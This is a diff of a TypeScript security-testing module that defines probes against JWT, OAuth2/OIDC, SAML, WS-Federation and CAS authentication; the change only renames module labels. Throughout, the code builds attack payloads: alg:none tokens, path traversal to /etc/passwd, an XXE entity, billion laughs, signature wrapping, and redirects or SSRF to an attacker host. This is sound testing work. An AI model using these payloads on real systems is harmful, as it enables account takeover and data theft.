@@ -51,23 +51,23 @@ const wsfedAny = (d: ComposeDraft) =>
 // --- context detection (Security Tests filtering) ---------------------------
 
 /**
- * Modules whose tests apply to one request draft: auth::common always; a module is
+ * Modules whose tests apply to one request draft: common always; a module is
  * added when its markers appear in the headers, URL or body. Two or more
- * mechanisms also add auth::chain.
+ * mechanisms also add chain.
  */
 export function detectAuthMechanisms(d: ComposeDraft): string[] {
     const found: string[] = []
-    if (hasJwt(d)) found.push('auth::jwt')
-    if (anyHas(d, /SAMLRequest|SAMLResponse/)) found.push('auth::saml')
+    if (hasJwt(d)) found.push('jwt')
+    if (anyHas(d, /SAMLRequest|SAMLResponse/)) found.push('saml')
     if (
         anyHas(d, /code=|state=|id_token=|access_token=/) ||
         urlHas(d, /\/(?:authorize|token|oauth2|openid)\b/)
     )
-        found.push('auth::oauth2_oidc')
-    if (anyHas(d, /wresult=|wctx=|wreply=/)) found.push('auth::wsfed')
-    if (urlHas(d, /[?&](?:ticket|service)=/) || urlHas(d, /\/cas\//)) found.push('auth::cas')
-    if (found.length >= 2) found.push('auth::chain')
-    found.push('auth::common')
+        found.push('oauth2_oidc')
+    if (anyHas(d, /wresult=|wctx=|wreply=/)) found.push('wsfed')
+    if (urlHas(d, /[?&](?:ticket|service)=/) || urlHas(d, /\/cas\//)) found.push('cas')
+    if (found.length >= 2) found.push('chain')
+    found.push('common')
     return found
 }
 
@@ -397,53 +397,47 @@ const mapWresult = (d: ComposeDraft, fn: (xml: string) => string): ComposeDraft 
 }
 
 export const authTests: AuthTest[] = [
-    // Module 1 — auth::jwt. Replay/observation probes (1.13, 1.14) resend the draft
+    // Module 1 — jwt. Replay/observation probes (1.13, 1.14) resend the draft
     // unchanged: the probe is the repeated submission itself.
-    M('auth::jwt', '1.1', 'alg:none acceptance', hasJwt, noneAlg),
+    M('jwt', '1.1', 'alg:none acceptance', hasJwt, noneAlg),
     // shortcut: alg swap only; re-signing RS256->HS256 needs the public key as HMAC secret, which the draft does not carry
     M(
-        'auth::jwt',
+        'jwt',
         '1.2',
         'RS256->HS256 confusion via public key',
         algIs('RS256', 'RS384', 'RS512'),
         (d) => editJwt(d, { alg: 'HS256' })
     ),
     M(
-        'auth::jwt',
+        'jwt',
         '1.3',
         'ES256/PS256->HS256 confusion',
         algIs('ES256', 'ES384', 'ES512', 'PS256', 'PS384', 'PS512'),
         (d) => editJwt(d, { alg: 'HS256' })
     ),
-    M('auth::jwt', '1.4', 'jku remote JWKS trust', hasJwt, (d) =>
+    M('jwt', '1.4', 'jku remote JWKS trust', hasJwt, (d) =>
         editJwt(d, { jku: `${ATTACKER}/jwks.json` })
     ),
-    M('auth::jwt', '1.5', 'x5u remote cert trust', hasJwt, (d) =>
+    M('jwt', '1.5', 'x5u remote cert trust', hasJwt, (d) =>
         editJwt(d, { x5u: `${ATTACKER}/cert.pem` })
     ),
-    M('auth::jwt', '1.6', 'kid path traversal / injection', hasJwt, (d) =>
+    M('jwt', '1.6', 'kid path traversal / injection', hasJwt, (d) =>
         editJwt(d, { kid: '../../etc/passwd' })
     ),
-    M('auth::jwt', '1.7', 'kid pointing to known file', hasJwt, (d) =>
-        editJwt(d, { kid: '/dev/null' })
-    ),
-    M('auth::jwt', '1.8', 'stripped signature with altered claims', hasJwt, (d) =>
+    M('jwt', '1.7', 'kid pointing to known file', hasJwt, (d) => editJwt(d, { kid: '/dev/null' })),
+    M('jwt', '1.8', 'stripped signature with altered claims', hasJwt, (d) =>
         editJwt(d, {}, { role: 'admin', is_admin: true, sub: 'admin' }, '')
     ),
-    M('auth::jwt', '1.9', 'aud not validated', hasJwt, (d) =>
-        editJwt(d, {}, { aud: 'other-service' })
-    ),
-    M('auth::jwt', '1.10', 'iss not validated', hasJwt, (d) =>
+    M('jwt', '1.9', 'aud not validated', hasJwt, (d) => editJwt(d, {}, { aud: 'other-service' })),
+    M('jwt', '1.10', 'iss not validated', hasJwt, (d) =>
         editJwt(d, {}, { iss: 'https://attacker.example' })
     ),
-    M('auth::jwt', '1.11', 'exp/nbf ignored', hasJwt, (d) =>
+    M('jwt', '1.11', 'exp/nbf ignored', hasJwt, (d) =>
         editJwt(d, {}, { exp: PAST, nbf: Math.floor(Date.now() / 1000) + 86400 })
     ),
-    M('auth::jwt', '1.12', 'token without exp accepted', hasJwt, (d) =>
-        editJwt(d, {}, { exp: null })
-    ),
+    M('jwt', '1.12', 'token without exp accepted', hasJwt, (d) => editJwt(d, {}, { exp: null })),
     M(
-        'auth::jwt',
+        'jwt',
         '1.13',
         'jti replay',
         (d) => {
@@ -452,53 +446,44 @@ export const authTests: AuthTest[] = [
         },
         (d) => d
     ),
-    M('auth::jwt', '1.14', 'weak HS256 secret', algIs('HS256', 'HS384', 'HS512')),
-    M('auth::jwt', '1.15', 'token accepted in query/cookie', hasJwt, (d) => {
+    M('jwt', '1.14', 'weak HS256 secret', algIs('HS256', 'HS384', 'HS512')),
+    M('jwt', '1.15', 'token accepted in query/cookie', hasJwt, (d) => {
         const tok = bearerToken(d)
         return tok ? urlParam(d, 'access_token', tok) : d
     }),
-    M('auth::jwt', '1.16', 'typ confusion', hasJwt, (d) => editJwt(d, { typ: 'at+jwt' })),
-    M('auth::jwt', '1.17', 'nested JWT', hasJwt, (d) =>
+    M('jwt', '1.16', 'typ confusion', hasJwt, (d) => editJwt(d, { typ: 'at+jwt' })),
+    M('jwt', '1.17', 'nested JWT', hasJwt, (d) =>
         mapJwt(d, (j) => {
             const inner = `${b64e(JSON.stringify(j.h))}.${b64e(JSON.stringify(j.p))}.${j.sig}`
             return `${b64e(JSON.stringify({ alg: 'HS256', typ: 'JWT' }))}.${b64e(JSON.stringify({ nested_token: inner }))}.`
         })
     ),
 
-    // Module 2 — auth::oauth2_oidc. Code/refresh-token reuse probes (2.6, 2.7,
+    // Module 2 — oauth2_oidc. Code/refresh-token reuse probes (2.6, 2.7,
     // 2.25-2.27) resend the token request unchanged.
-    M('auth::oauth2_oidc', '2.1', 'redirect_uri path traversal', hasParam('redirect_uri'), (d) =>
+    M('oauth2_oidc', '2.1', 'redirect_uri path traversal', hasParam('redirect_uri'), (d) =>
         setRedirectLike(d, 'redirect_uri', traversalUrl)
     ),
-    M(
-        'auth::oauth2_oidc',
-        '2.2',
-        'redirect_uri deceptive subdomain',
-        hasParam('redirect_uri'),
-        (d) => setRedirectLike(d, 'redirect_uri', deceptiveHost)
+    M('oauth2_oidc', '2.2', 'redirect_uri deceptive subdomain', hasParam('redirect_uri'), (d) =>
+        setRedirectLike(d, 'redirect_uri', deceptiveHost)
     ),
-    M(
-        'auth::oauth2_oidc',
-        '2.3',
-        'redirect_uri scheme/port change',
-        hasParam('redirect_uri'),
-        (d) =>
-            setRedirectLike(d, 'redirect_uri', (v) => {
-                if (!v) return 'http://app.test:8080/callback'
-                try {
-                    const u = new URL(v)
-                    u.protocol = u.protocol === 'https:' ? 'http:' : 'https:'
-                    u.port = u.port ? '' : '8080'
-                    return u.toString()
-                } catch {
-                    return v
-                }
-            })
+    M('oauth2_oidc', '2.3', 'redirect_uri scheme/port change', hasParam('redirect_uri'), (d) =>
+        setRedirectLike(d, 'redirect_uri', (v) => {
+            if (!v) return 'http://app.test:8080/callback'
+            try {
+                const u = new URL(v)
+                u.protocol = u.protocol === 'https:' ? 'http:' : 'https:'
+                u.port = u.port ? '' : '8080'
+                return u.toString()
+            } catch {
+                return v
+            }
+        })
     ),
-    M('auth::oauth2_oidc', '2.4', 'redirect_uri param pollution', hasParam('redirect_uri'), (d) =>
+    M('oauth2_oidc', '2.4', 'redirect_uri param pollution', hasParam('redirect_uri'), (d) =>
         polluteParam(d, 'redirect_uri', `${ATTACKER}/callback`)
     ),
-    M('auth::oauth2_oidc', '2.5', 'redirect_uri loose matching', hasParam('redirect_uri'), (d) =>
+    M('oauth2_oidc', '2.5', 'redirect_uri loose matching', hasParam('redirect_uri'), (d) =>
         setRedirectLike(d, 'redirect_uri', (v) => {
             if (!v) return 'https://app.test@attacker.example/callback'
             try {
@@ -510,42 +495,42 @@ export const authTests: AuthTest[] = [
         })
     ),
     M(
-        'auth::oauth2_oidc',
+        'oauth2_oidc',
         '2.6',
         'reusable authorization code',
         (d) => hasParam('code')(d) && isTokenReq(d)
     ),
     M(
-        'auth::oauth2_oidc',
+        'oauth2_oidc',
         '2.7',
         'long-lived authorization code',
         (d) => hasParam('code')(d) && isTokenReq(d)
     ),
     M(
-        'auth::oauth2_oidc',
+        'oauth2_oidc',
         '2.8',
         'code used with other client_id',
         (d) => hasParam('code')(d) && isTokenReq(d),
         (d) => setAnyParam(d, 'client_id', 'other-client', 'body')
     ),
     M(
-        'auth::oauth2_oidc',
+        'oauth2_oidc',
         '2.9',
         'code used with other redirect_uri',
         (d) => hasParam('code')(d) && isTokenReq(d),
         (d) => setAnyParam(d, 'redirect_uri', 'https://app.test/other-callback', 'body')
     ),
     M(
-        'auth::oauth2_oidc',
+        'oauth2_oidc',
         '2.10',
         'code used by other user',
         (d) => hasParam('code')(d) && isTokenReq(d),
         foreignSession
     ),
-    M('auth::oauth2_oidc', '2.11', 'missing PKCE on public client', isAuthorize, (d) =>
+    M('oauth2_oidc', '2.11', 'missing PKCE on public client', isAuthorize, (d) =>
         setAnyParam(setAnyParam(d, 'code_challenge', null), 'code_challenge_method', null)
     ),
-    M('auth::oauth2_oidc', '2.12', 'weak PKCE method', isAuthorize, (d) =>
+    M('oauth2_oidc', '2.12', 'weak PKCE method', isAuthorize, (d) =>
         setAnyParam(
             setAnyParam(d, 'code_challenge', 'tapline-predictable-verifier'),
             'code_challenge_method',
@@ -553,38 +538,36 @@ export const authTests: AuthTest[] = [
         )
     ),
     M(
-        'auth::oauth2_oidc',
+        'oauth2_oidc',
         '2.13',
         'PKCE downgrade',
         (d) => hasParam('code')(d) && isTokenReq(d),
         (d) => setAnyParam(d, 'code_verifier', null, 'body')
     ),
-    M('auth::oauth2_oidc', '2.14', 'missing state (login CSRF)', isAuthorize, (d) =>
+    M('oauth2_oidc', '2.14', 'missing state (login CSRF)', isAuthorize, (d) =>
         setAnyParam(d, 'state', null)
     ),
-    M('auth::oauth2_oidc', '2.15', 'predictable/reusable state', isAuthorize, (d) =>
+    M('oauth2_oidc', '2.15', 'predictable/reusable state', isAuthorize, (d) =>
         setAnyParam(d, 'state', '12345')
     ),
-    M('auth::oauth2_oidc', '2.16', 'missing nonce', isAuthorize, (d) =>
-        setAnyParam(d, 'nonce', null)
-    ),
+    M('oauth2_oidc', '2.16', 'missing nonce', isAuthorize, (d) => setAnyParam(d, 'nonce', null)),
     M(
-        'auth::oauth2_oidc',
+        'oauth2_oidc',
         '2.17',
         'id_token aud/azp mismatch',
         (d) => hasJwt(d) && oauthAny(d),
         (d) => editJwt(d, {}, { aud: 'other-client', azp: 'other-client' })
     ),
-    M('auth::oauth2_oidc', '2.18', 'id_token alg:none', (d) => hasJwt(d) && oauthAny(d), noneAlg),
+    M('oauth2_oidc', '2.18', 'id_token alg:none', (d) => hasJwt(d) && oauthAny(d), noneAlg),
     M(
-        'auth::oauth2_oidc',
+        'oauth2_oidc',
         '2.19',
         'scope elevation',
         (d) => isAuthorize(d) || isTokenReq(d),
         (d) => setAnyParam(d, 'scope', elevatedScope(d), isAuthorize(d) ? 'url' : 'body')
     ),
     M(
-        'auth::oauth2_oidc',
+        'oauth2_oidc',
         '2.20',
         'scope not validated on resource',
         (d) => isTokenReq(d),
@@ -596,45 +579,41 @@ export const authTests: AuthTest[] = [
                 'body'
             )
     ),
-    M('auth::oauth2_oidc', '2.21', 'implicit flow enabled', isAuthorize, (d) =>
+    M('oauth2_oidc', '2.21', 'implicit flow enabled', isAuthorize, (d) =>
         setAnyParam(d, 'response_type', 'token')
     ),
-    M('auth::oauth2_oidc', '2.22', 'response_mode leak', isAuthorize, (d) =>
+    M('oauth2_oidc', '2.22', 'response_mode leak', isAuthorize, (d) =>
         setAnyParam(d, 'response_mode', 'form_post')
     ),
-    M('auth::oauth2_oidc', '2.23', 'client auth none accepted', isTokenReq, (d) =>
+    M('oauth2_oidc', '2.23', 'client auth none accepted', isTokenReq, (d) =>
         removeHeader(setAnyParam(d, 'client_secret', null, 'body'), 'Authorization')
     ),
-    M('auth::oauth2_oidc', '2.24', 'client_secret in URL', isTokenReq, (d) => {
+    M('oauth2_oidc', '2.24', 'client_secret in URL', isTokenReq, (d) => {
         const secret = getAnyParam(d, 'client_secret') ?? 'tapline-secret'
         return urlParam(bodyParam(d, 'client_secret', null), 'client_secret', secret)
     }),
-    M('auth::oauth2_oidc', '2.25', 'no refresh token rotation', (d) => anyHas(d, /refresh_token/i)),
-    M('auth::oauth2_oidc', '2.26', 'refresh token after revocation', (d) =>
-        anyHas(d, /refresh_token/i)
-    ),
-    M('auth::oauth2_oidc', '2.27', 'refresh token reuse detection', (d) =>
-        anyHas(d, /refresh_token/i)
-    ),
+    M('oauth2_oidc', '2.25', 'no refresh token rotation', (d) => anyHas(d, /refresh_token/i)),
+    M('oauth2_oidc', '2.26', 'refresh token after revocation', (d) => anyHas(d, /refresh_token/i)),
+    M('oauth2_oidc', '2.27', 'refresh token reuse detection', (d) => anyHas(d, /refresh_token/i)),
     M(
-        'auth::oauth2_oidc',
+        'oauth2_oidc',
         '2.28',
         'open redirect post_logout',
         (d) => hasParam('post_logout_redirect_uri')(d) || /logout/i.test(d.url),
         (d) => setAnyParam(d, 'post_logout_redirect_uri', `${ATTACKER}/`, 'url')
     ),
-    M('auth::oauth2_oidc', '2.29', 'prompt=none without session', isAuthorize, (d) =>
+    M('oauth2_oidc', '2.29', 'prompt=none without session', isAuthorize, (d) =>
         setAnyParam(d, 'prompt', 'none')
     ),
     M(
-        'auth::oauth2_oidc',
+        'oauth2_oidc',
         '2.30',
         'max_age/auth_time ignored',
         (d) => isAuthorize(d) || (hasJwt(d) && oauthAny(d)),
         (d) => editJwt(setAnyParam(d, 'max_age', '0'), {}, { auth_time: 0 })
     ),
     M(
-        'auth::oauth2_oidc',
+        'oauth2_oidc',
         '2.31',
         'open DCR',
         (d) => anyHas(d, /register|registration/i),
@@ -650,16 +629,16 @@ export const authTests: AuthTest[] = [
             })
         })
     ),
-    M('auth::oauth2_oidc', '2.32', 'untrusted request/request_uri', isAuthorize, (d) =>
+    M('oauth2_oidc', '2.32', 'untrusted request/request_uri', isAuthorize, (d) =>
         setAnyParam(d, 'request_uri', `${ATTACKER}/request.jwt`)
     ),
 
-    // Module 3 — auth::saml. 3.9 replay resends the response unchanged.
-    M('auth::saml', '3.1', 'unsigned assertion accepted', samlBody, (d) => doXml(d, removeSigs)),
-    M('auth::saml', '3.2', 'XSW1', samlBody, (d) => doXml(d, xsw1)),
-    M('auth::saml', '3.3', 'XSW2', samlBody, (d) => doXml(d, xsw2)),
-    M('auth::saml', '3.4', 'XSW3-XSW8 variants', samlBody, (d) => doXml(d, xswNested)),
-    M('auth::saml', '3.5', 'comment injection in canonicalization', samlBody, (d) =>
+    // Module 3 — saml. 3.9 replay resends the response unchanged.
+    M('saml', '3.1', 'unsigned assertion accepted', samlBody, (d) => doXml(d, removeSigs)),
+    M('saml', '3.2', 'XSW1', samlBody, (d) => doXml(d, xsw1)),
+    M('saml', '3.3', 'XSW2', samlBody, (d) => doXml(d, xsw2)),
+    M('saml', '3.4', 'XSW3-XSW8 variants', samlBody, (d) => doXml(d, xswNested)),
+    M('saml', '3.5', 'comment injection in canonicalization', samlBody, (d) =>
         doXml(d, (s) =>
             s.replace(
                 /(<(?:[\w-]+:)?(?:NameID|NameIdentifier)(?:\s[^>]*)?>)([^<@\s]+)(@)/,
@@ -667,8 +646,8 @@ export const authTests: AuthTest[] = [
             )
         )
     ),
-    M('auth::saml', '3.6', 'namespace confusion', samlBody, (d) => doXml(d, renameSigNs)),
-    M('auth::saml', '3.7', 'signature on Response vs Assertion', samlBody, (d) =>
+    M('saml', '3.6', 'namespace confusion', samlBody, (d) => doXml(d, renameSigNs)),
+    M('saml', '3.7', 'signature on Response vs Assertion', samlBody, (d) =>
         doXml(d, (s) => {
             const m = s.match(SIGNATURE_RE)
             if (!m) return s
@@ -676,11 +655,11 @@ export const authTests: AuthTest[] = [
             return insertBeforeResponseClose(without, m[0])
         })
     ),
-    M('auth::saml', '3.8', 'NotOnOrAfter/NotBefore ignored', samlBody, (d) =>
+    M('saml', '3.8', 'NotOnOrAfter/NotBefore ignored', samlBody, (d) =>
         doXml(d, expiredConditions)
     ),
-    M('auth::saml', '3.9', 'SAMLResponse replay', samlBody),
-    M('auth::saml', '3.10', 'Recipient/Destination not validated', samlBody, (d) =>
+    M('saml', '3.9', 'SAMLResponse replay', samlBody),
+    M('saml', '3.10', 'Recipient/Destination not validated', samlBody, (d) =>
         doXml(d, (s) =>
             xmlAttr(
                 xmlAttr(s, 'Recipient', `${ATTACKER}/acs`, 'SubjectConfirmationData'),
@@ -690,16 +669,16 @@ export const authTests: AuthTest[] = [
             )
         )
     ),
-    M('auth::saml', '3.11', 'InResponseTo not validated', samlBody, (d) =>
+    M('saml', '3.11', 'InResponseTo not validated', samlBody, (d) =>
         doXml(d, (s) => xmlAttr(s, 'InResponseTo', '_attacker-request', 'Response'))
     ),
-    M('auth::saml', '3.12', 'Audience not validated', samlBody, (d) =>
+    M('saml', '3.12', 'Audience not validated', samlBody, (d) =>
         doXml(d, (s) => xmlText(s, 'Audience', `${ATTACKER}/sp`))
     ),
-    M('auth::saml', '3.13', 'Issuer not allowlisted', samlBody, (d) =>
+    M('saml', '3.13', 'Issuer not allowlisted', samlBody, (d) =>
         doXml(d, (s) => xmlText(s, 'Issuer', `${ATTACKER}/idp`))
     ),
-    M('auth::saml', '3.14', 'XXE', samlBody, (d) =>
+    M('saml', '3.14', 'XXE', samlBody, (d) =>
         doXml(d, (s) =>
             xmlText(
                 withDoctype(s, '<!DOCTYPE foo [<!ENTITY xxe SYSTEM "file:///etc/passwd">]>'),
@@ -708,7 +687,7 @@ export const authTests: AuthTest[] = [
             )
         )
     ),
-    M('auth::saml', '3.15', 'billion laughs', samlBody, (d) =>
+    M('saml', '3.15', 'billion laughs', samlBody, (d) =>
         doXml(d, (s) =>
             xmlText(
                 withDoctype(
@@ -724,14 +703,14 @@ export const authTests: AuthTest[] = [
         )
     ),
     M(
-        'auth::saml',
+        'saml',
         '3.16',
         'AuthnRequest redirect to attacker IdP',
         (d) => anyHas(d, /AuthnRequest/i),
         (d) => doXml(d, (s) => xmlAttr(s, 'Destination', `${ATTACKER}/idp`, 'AuthnRequest'))
     ),
     M(
-        'auth::saml',
+        'saml',
         '3.17',
         'RelayState open redirect',
         (d) => hasParam('RelayState')(d) || samlAny(d),
@@ -743,70 +722,68 @@ export const authTests: AuthTest[] = [
                 bodyHas(d, /SAMLResponse=/) ? 'body' : 'url'
             )
     ),
-    M('auth::saml', '3.18', 'weak signature algorithm', samlBody, (d) => doXml(d, weakAlg)),
-    M('auth::saml', '3.19', 'attacker KeyInfo trusted', samlBody, (d) =>
+    M('saml', '3.18', 'weak signature algorithm', samlBody, (d) => doXml(d, weakAlg)),
+    M('saml', '3.19', 'attacker KeyInfo trusted', samlBody, (d) =>
         doXml(d, (s) => xmlText(s, 'X509Certificate', 'QVRUQUNLRVI='))
     ),
-    M('auth::saml', '3.20', 'IdP/SP confusion', samlBody, (d) =>
+    M('saml', '3.20', 'IdP/SP confusion', samlBody, (d) =>
         doXml(d, (s) => {
             const aud = s.match(/<[\w-]+:Audience>([^<]*)</)?.[1]
             return xmlText(s, 'Issuer', aud ?? 'https://app.test/sp')
         })
     ),
 
-    // Module 4 — auth::wsfed
-    M('auth::wsfed', '4.1', 'wresult tampering', hasParam('wresult'), (d) =>
-        mapWresult(d, tamperName)
-    ),
-    M('auth::wsfed', '4.2', 'wctx not bound', hasParam('wctx'), (d) =>
+    // Module 4 — wsfed
+    M('wsfed', '4.1', 'wresult tampering', hasParam('wresult'), (d) => mapWresult(d, tamperName)),
+    M('wsfed', '4.2', 'wctx not bound', hasParam('wctx'), (d) =>
         setAnyParam(d, 'wctx', 'attacker-session')
     ),
-    M('auth::wsfed', '4.3', 'wreply open redirect', hasParam('wreply'), (d) =>
+    M('wsfed', '4.3', 'wreply open redirect', hasParam('wreply'), (d) =>
         setAnyParam(d, 'wreply', `${ATTACKER}/`)
     ),
-    M('auth::wsfed', '4.4', 'wreply traversal/subdomain', hasParam('wreply'), (d) =>
+    M('wsfed', '4.4', 'wreply traversal/subdomain', hasParam('wreply'), (d) =>
         setRedirectLike(d, 'wreply', deceptiveHost)
     ),
-    M('auth::wsfed', '4.5', 'unsigned/wrapped assertion in wresult', hasParam('wresult'), (d) =>
+    M('wsfed', '4.5', 'unsigned/wrapped assertion in wresult', hasParam('wresult'), (d) =>
         mapWresult(d, removeSigs)
     ),
-    M('auth::wsfed', '4.6', 'insecure deserialization', hasParam('wresult'), (d) =>
+    M('wsfed', '4.6', 'insecure deserialization', hasParam('wresult'), (d) =>
         setAnyParam(d, 'wresult', b64e('tapline-deserialization-probe'))
     ),
-    M('auth::wsfed', '4.7', 'wctx leaked in cookie', hasParam('wctx'), (d) => {
+    M('wsfed', '4.7', 'wctx leaked in cookie', hasParam('wctx'), (d) => {
         const v = getAnyParam(d, 'wctx') ?? ''
         return v ? setHeader(d, 'Cookie', `wctx=${v}`) : d
     }),
-    M('auth::wsfed', '4.8', 'logout CSRF', wsfedAny, (d) =>
+    M('wsfed', '4.8', 'logout CSRF', wsfedAny, (d) =>
         setAnyParam(setAnyParam(d, 'wa', 'wsignout1.0'), 'wreply', `${ATTACKER}/`)
     ),
     M(
-        'auth::wsfed',
+        'wsfed',
         '4.9',
         'wtrealm/wreply not allowlisted',
         (d) => hasParam('wtrealm')(d) || hasParam('wreply')(d),
         (d) => setAnyParam(setAnyParam(d, 'wtrealm', `${ATTACKER}/`), 'wreply', `${ATTACKER}/`)
     ),
     M(
-        'auth::wsfed',
+        'wsfed',
         '4.10',
         'wfresh/wauth ignored',
         (d) => hasParam('wfresh')(d) || hasParam('wauth')(d) || wsfedAny(d),
         (d) => setAnyParam(setAnyParam(d, 'wfresh', '0'), 'wauth', '2000-01-01T00:00:00Z')
     ),
 
-    // Module 5 — auth::cas. 5.1 ticket replay resends the draft unchanged.
-    M('auth::cas', '5.1', 'service ticket replay', (d) => hasParam('ticket')(d) && casAny(d)),
-    M('auth::cas', '5.2', 'long-lived ticket', casAny, (d) => setAnyParam(d, 'renew', null)),
-    M('auth::cas', '5.3', 'login CSRF', casAny, foreignSession),
-    M('auth::cas', '5.4', 'service path traversal', hasParam('service'), (d) =>
+    // Module 5 — cas. 5.1 ticket replay resends the draft unchanged.
+    M('cas', '5.1', 'service ticket replay', (d) => hasParam('ticket')(d) && casAny(d)),
+    M('cas', '5.2', 'long-lived ticket', casAny, (d) => setAnyParam(d, 'renew', null)),
+    M('cas', '5.3', 'login CSRF', casAny, foreignSession),
+    M('cas', '5.4', 'service path traversal', hasParam('service'), (d) =>
         setRedirectLike(d, 'service', (v) =>
             v
                 ? v.replace(/\/?$/, '') + '/..//attacker.example/'
                 : 'https://app.test/callback/..//attacker.example/'
         )
     ),
-    M('auth::cas', '5.5', 'service origin change', hasParam('service'), (d) =>
+    M('cas', '5.5', 'service origin change', hasParam('service'), (d) =>
         setRedirectLike(d, 'service', (v) => {
             if (!v) return `${ATTACKER}/callback`
             try {
@@ -819,32 +796,32 @@ export const authTests: AuthTest[] = [
         })
     ),
     M(
-        'auth::cas',
+        'cas',
         '5.6',
         'pgtUrl SSRF',
         (d) => hasParam('pgtUrl')(d) || casAny(d),
         (d) => setAnyParam(d, 'pgtUrl', `${ATTACKER}/pgt`)
     ),
     M(
-        'auth::cas',
+        'cas',
         '5.7',
         'ticket path traversal',
         (d) => hasParam('ticket')(d) && casAny(d),
         (d) => setAnyParam(d, 'ticket', '../../etc/passwd')
     ),
-    M('auth::cas', '5.8', 'renew ignored', casAny, (d) => setAnyParam(d, 'renew', 'true')),
-    M('auth::cas', '5.9', 'gateway leaks auth', casAny, (d) => setAnyParam(d, 'gateway', 'true')),
-    M('auth::cas', '5.10', 'ticket validation without TLS', casAny, (d) => ({
+    M('cas', '5.8', 'renew ignored', casAny, (d) => setAnyParam(d, 'renew', 'true')),
+    M('cas', '5.9', 'gateway leaks auth', casAny, (d) => setAnyParam(d, 'gateway', 'true')),
+    M('cas', '5.10', 'ticket validation without TLS', casAny, (d) => ({
         ...d,
         url: d.url.replace(/^https:/i, 'http:')
     })),
 
-    // Module 6 — auth::chain. 6.8 logout replay resends the logout request unchanged.
-    M('auth::chain', '6.1', 'aud not validated across services', hasJwt, (d) =>
+    // Module 6 — chain. 6.8 logout replay resends the logout request unchanged.
+    M('chain', '6.1', 'aud not validated across services', hasJwt, (d) =>
         editJwt(d, {}, { aud: 'other-service' })
     ),
     M(
-        'auth::chain',
+        'chain',
         '6.2',
         'ID token used as access token',
         (d) => hasParam('id_token')(d) || (hasJwt(d) && oauthAny(d)),
@@ -856,7 +833,7 @@ export const authTests: AuthTest[] = [
         }
     ),
     M(
-        'auth::chain',
+        'chain',
         '6.3',
         'SAML assertion as OIDC token',
         (d) => samlAny(d) || hasJwt(d) || oauthAny(d),
@@ -874,7 +851,7 @@ export const authTests: AuthTest[] = [
                   }
     ),
     M(
-        'auth::chain',
+        'chain',
         '6.4',
         'AuthnRequest to OIDC endpoint',
         (d) => isAuthorize(d) || samlAny(d),
@@ -890,11 +867,11 @@ export const authTests: AuthTest[] = [
                           '</samlp:AuthnRequest>'
                   }
     ),
-    M('auth::chain', '6.5', 'cross-tenant token acceptance', hasJwt, (d) =>
+    M('chain', '6.5', 'cross-tenant token acceptance', hasJwt, (d) =>
         editJwt(d, {}, { iss: 'https://attacker-tenant.example', tid: 'other-tenant' })
     ),
     M(
-        'auth::chain',
+        'chain',
         '6.6',
         'role escalation via act/may_act',
         (d) => hasJwt(d) || anyHas(d, /token-exchange|subject_token=/i),
@@ -903,19 +880,19 @@ export const authTests: AuthTest[] = [
                 ? editJwt(d, {}, { act: { sub: 'admin' }, may_act: { sub: 'admin' } })
                 : setAnyParam(d, 'act', '{"sub":"admin"}', 'body')
     ),
-    M('auth::chain', '6.7', 'subject confusion across protocols', hasJwt, (d) =>
+    M('chain', '6.7', 'subject confusion across protocols', hasJwt, (d) =>
         editJwt(d, {}, { sub: 'admin' })
     ),
-    M('auth::chain', '6.8', 'logout not propagated', (d) => anyHas(d, /logout/i)),
+    M('chain', '6.8', 'logout not propagated', (d) => anyHas(d, /logout/i)),
     M(
-        'auth::chain',
+        'chain',
         '6.9',
         'insecure SSO cookies',
         (d) => header(d, 'Cookie') || hasJwt(d) || samlAny(d) || oauthAny(d),
         (d) => setHeader(d, 'Cookie', 'session=tapline-probe')
     ),
     M(
-        'auth::chain',
+        'chain',
         '6.10',
         'token exchange type confusion',
         (d) => hasParam('subject_token')(d) || anyHas(d, /token-exchange/i),
@@ -923,11 +900,11 @@ export const authTests: AuthTest[] = [
             setAnyParam(d, 'subject_token_type', 'urn:ietf:params:oauth:token-type:saml2', 'body')
     ),
 
-    // Module 7 — auth::common. 7.1 (timing) and 7.7 (response caching) are
+    // Module 7 — common. 7.1 (timing) and 7.7 (response caching) are
     // observation probes: the draft is sent unchanged and the reply is compared.
-    M('auth::common', '7.1', 'non-constant-time signature compare', () => true),
+    M('common', '7.1', 'non-constant-time signature compare', () => true),
     M(
-        'auth::common',
+        'common',
         '7.2',
         'case-insensitive token validation',
         () => true,
@@ -940,7 +917,7 @@ export const authTests: AuthTest[] = [
         })
     ),
     M(
-        'auth::common',
+        'common',
         '7.3',
         'duplicate Authorization headers',
         () => true,
@@ -953,7 +930,7 @@ export const authTests: AuthTest[] = [
         }
     ),
     M(
-        'auth::common',
+        'common',
         '7.4',
         'token accepted in multiple transports',
         () => true,
@@ -973,7 +950,7 @@ export const authTests: AuthTest[] = [
         }
     ),
     M(
-        'auth::common',
+        'common',
         '7.5',
         'token existence enumeration',
         () => true,
@@ -989,15 +966,15 @@ export const authTests: AuthTest[] = [
                 : d
     ),
     M(
-        'auth::common',
+        'common',
         '7.6',
         'CORS * with credentials',
         () => true,
         (d) => setHeader(d, 'Origin', ATTACKER)
     ),
-    M('auth::common', '7.7', 'cached token responses', () => true),
+    M('common', '7.7', 'cached token responses', () => true),
     M(
-        'auth::common',
+        'common',
         '7.8',
         'tokens in logs/Referer',
         () => true,
